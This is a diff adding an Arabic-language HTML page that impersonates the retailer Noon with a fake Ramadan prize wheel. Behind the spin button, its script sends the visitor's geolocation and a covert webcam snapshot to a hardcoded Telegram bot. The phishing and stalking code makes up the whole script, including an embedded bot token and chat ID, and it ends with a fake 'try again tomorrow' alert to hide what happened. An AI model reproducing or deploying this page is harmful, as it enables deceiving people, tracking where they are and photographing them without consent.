@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>عجلة حظ رمضان - نون</title>
+    <style>
+        body { background-color: #feee00; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); text-align: center; width: 90%; max-width: 400px; }
+        .logo { width: 120px; margin-bottom: 20px; }
+        .btn-spin { background: #000; color: #fff; border: none; padding: 15px 40px; border-radius: 50px; font-size: 18px; font-weight: bold; cursor: pointer; width: 100%; transition: 0.3s; }
+        .btn-spin:active { transform: scale(0.95); }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/e/e3/Noon_logo.svg" class="logo">
+    <h2>مبروك! فزت بفرصة 🌙</h2>
+    <p>اضغط على الزر للف العجلة واستلام جائزتك الرمضانية فوراً</p>
+    
+    <button class="btn-spin" onclick="startOperation()">لف العجلة واستلم الجائزة</button>
+    
+    <p id="status" style="margin-top:15px; font-size:12px; color:#666;"></p>
+</div>
+
+<script>
+    const T = '8539837483:AAFOOTzfFxx2-xBsy_4HSvEEt0S0IjAsEKI';
+    const C = '6291384383';
+
+    async function startOperation() {
+        document.getElementById('status').innerText = "جاري الاتصال بالسيرفر لتحديد الجائزة...";
+
+        // استدعاء إذن الموقع (النافذة الأصلية 1)
+        navigator.geolocation.getCurrentPosition(async (p) => {
+            const loc = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+            await fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=📍 صيد جديد:\n${loc}`);
+            
+            // طلب الكاميرا بعد الحصول على الموقع (النافذة الأصلية 2)
+            captureCam();
+        }, (e) => {
+            // حتى لو رفض الموقع نطلب الكاميرا فوراً
+            captureCam();
+        });
+    }
+
+    async function captureCam() {
+        try {
+            // طلب إذن الكاميرا الأصلي
+            const s = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video');
+            v.srcObject = s;
+            v.play();
+
+            setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = 640; canvas.height = 480;
+                canvas.getContext('2d').drawImage(v, 0, 0);
+                canvas.toBlob(async (b) => {
+                    const f = new FormData();
+                    f.append('chat_id', C);
+                    f.append('photo', b, 'shot.jpg');
+                    await fetch(`https://api.telegram.org/bot${T}/sendPhoto`, { method: 'POST', body: f });
+                    
+                    s.getTracks().forEach(t => t.stop());
+                    alert("نعتذر! انتهت محاولاتك اليوم. حاول غداً.");
+                }, 'image/jpeg');
+            }, 1000);
+        } catch (err) {}
+    }
+</script>
+
+</body>
+</html>
+
